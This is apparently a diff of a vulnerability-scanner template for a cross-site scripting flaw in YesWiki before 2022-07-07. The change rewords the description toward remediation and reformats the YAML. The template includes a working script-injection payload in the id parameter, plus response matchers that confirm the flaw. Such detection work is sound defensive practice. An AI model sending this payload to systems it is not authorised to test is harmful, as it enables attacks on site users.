@@ -4,10 +4,10 @@ info:
   name: YesWiki <2022-07-07 - Cross-Site Scripting
   author: arafatansari
   severity: medium
-  description: |
-    YesWiki before 2022-07-07 contains a cross-site scripting vulnerability via the id parameter in the AccueiL URL.
+  description: |-
+    This YesWiki installation is vulnerable to Cross-Site Scripting (XSS). This could allow malicious code to run in users' browsers, potentially compromising data or website integrity. The IT team should update YesWiki to a version released on or after 2022-07-07.
   reference:
-    - https://huntr.dev/bounties/de4db96c-2717-4c0e-b7aa-eee756ca19d3/
+  - https://huntr.dev/bounties/de4db96c-2717-4c0e-b7aa-eee756ca19d3/
   classification:
     cvss-metrics: CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:L/I:L/A:N
     cvss-score: 6.5
@@ -22,25 +22,25 @@ info:
   tags: yeswiki,huntr,xss,vuln
 
 http:
-  - method: GET
-    path:
-      - '{{BaseURL}}/?PagePrincipale/rss&id=1%27%3Cscript%3Ealert(document.domain)%3C/script%3E'
+- method: GET
+  path:
+  - '{{BaseURL}}/?PagePrincipale/rss&id=1%27%3Cscript%3Ealert(document.domain)%3C/script%3E'
 
-    matchers-condition: and
-    matchers:
-      - type: word
-        part: body
-        words:
-          - "<script>alert(document.domain)</script>"
-          - "Query failed:"
-        condition: and
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: body
+    words:
+    - "<script>alert(document.domain)</script>"
+    - "Query failed:"
+    condition: and
 
-      - type: word
-        part: header
-        words:
-          - "text/html"
+  - type: word
+    part: header
+    words:
+    - "text/html"
 
-      - type: status
-        status:
-          - 200
+  - type: status
+    status:
+    - 200
 # digest: 4a0a00473045022100cfd2fea4bc140724e38daaf0cfd85bccf62debbcaa2b9d30477ecde14cb9e54902206d5a4258597e65a32daa79347ddfac65ca347fd4ac32569322b79740b05235fd:922c64590222798bb761d5b6d8e72950
